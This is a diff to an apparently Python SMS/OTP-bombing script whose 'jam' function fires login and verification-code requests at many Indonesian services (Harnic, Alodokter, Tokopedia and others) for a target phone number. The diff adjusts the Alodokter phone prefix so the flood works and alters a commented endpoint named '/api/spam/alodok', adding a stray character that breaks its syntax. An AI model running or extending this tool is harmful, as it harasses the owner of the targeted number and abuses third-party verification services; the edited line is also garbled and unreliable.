@@ -88,7 +88,7 @@ def jam(nomor, show_log):
         
         req("POST", "Harnic", "https://harnic.id:443/login/phone_auth_OTP", show_log=show_log, data={'phone':nomor})
         
-        req("POST", "Alodokter", "https://www.alodokter.com/login-with-phone-number", show_log=show_log, data=json.dumps({"user": {"phone": "0"+nomor}}))
+        req("POST", "Alodokter", "https://www.alodokter.com/login-with-phone-number", show_log=show_log, data=json.dumps({"user": {"phone": "+62"+nomor}}))
         
         # (Opsional) Tokopedia agak rawan gagal karena butuh token
         try:
@@ -109,7 +109,7 @@ def jam(nomor, show_log):
         # req("POST", "Payfazz", "https://api.payfazz.com/v2/phoneVerifications", data={"phone":"0"+nomor})
         # req("GET", "Redbus", f"https://m.redbus.id/api/getOtp?number={nomor}&cc=62&whatsAppOpted=True")
         # req("POST", "DuniaGames", "https://api.duniagames.co.id/api/transaction/v1/top-up/transaction/req-otp/", json={"phoneNumber":("0"+b),"inquiryId":"219424679"})
-        # req("POST", "Alodoc", "https://nuubi.herokuapp.com/api/spam/alodok", data={"number":nomor})
+        # req("POST", "Alodoc", "https://nuubi.herokuapp.com/api/spam/alodok"h, data={"number":nomor})
         # req("POST", "Justdial", f"https://t.justdial.com/api/india_api_write/10aug2016/sendvcode.php?mobile={nomor}")
         # req("POST", "ConfirmTkt", f"https://securedapi.confirmtkt.com/api/platform/register?mobileNumber={nomor}")
         # req("POST", "MPL", "https://global-api.mpl.live/auth/init/otp", data='{"countryCode":62,"mobileNumber":"' + b + '","referrerCode":"","signUpOfferCode":"","imei":{"imei1":"","imei2":""},"gameId":1000002,"ivbb":"","userUid":"a0861be9-9c71-44ae-b9a2-6a63b8edba48"}')
